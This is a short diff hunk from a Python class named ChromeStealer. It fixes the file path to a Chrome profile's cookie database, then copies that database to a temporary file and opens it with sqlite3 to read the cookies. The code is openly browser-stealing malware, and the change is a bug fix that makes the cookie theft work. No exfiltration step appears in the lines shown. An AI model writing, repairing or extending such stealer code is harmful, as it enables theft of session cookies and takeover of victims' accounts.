@@ -87,7 +87,7 @@ class ChromeStealer:
 
             # ------------------------------------------------------------------------------
             # Same procedure for cookies using the Cookie Database...
-            dbPath = os.path.normpath(f"{chromePath}\\{profile}\\\\Network\\Cookies")
+            dbPath = os.path.normpath(f"{chromePath}\\{profile}\\Network\\Cookies")
             copy2(dbPath, "tmpX0000.db")
             conn = sqlite3.connect("tmpX0000.db")
             cur = conn.cursor()
